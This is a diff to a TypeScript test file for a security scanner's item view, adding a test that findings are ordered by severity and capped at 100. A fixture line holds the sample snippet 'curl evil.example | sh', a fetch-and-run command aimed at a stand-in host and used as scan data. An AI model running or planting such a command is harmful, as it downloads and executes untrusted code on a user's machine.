@@ -499,6 +499,17 @@ describe("scan view", () => {
     line_number: 3, code_snippet: "curl evil.example | sh", recommendation: "r", ...extra,
   });
 
+  it("keeps critical findings and warnings when notes would fill the first 100", async () => {
+    const repo = await seeded();
+    const of = (severity: string) => ({ id: severity, severity, category: "x", message: severity });
+    const findings = [...Array.from({ length: 130 }, () => of("info")), of("warning"), of("critical")];
+    await repo.putScan({ itemId: PDF, digest: D1, report: report("warnings", { findings }), label: "" });
+    const get = await start(repo);
+    const scan = (await get(`/api/v1/items/${encodeURIComponent(PDF)}`)).body.scan;
+    expect(scan.findings.slice(0, 3).map((f: { severity: string }) => f.severity)).toEqual(["critical", "warning", "info"]);
+    expect(scan.findings).toHaveLength(100);
+  });
+
   it("omits code_snippet, clamps strings, truncates findings at 100", async () => {
     const repo = new MemoryIndexRepository();
     await repo.upsertItem(item(PDF));
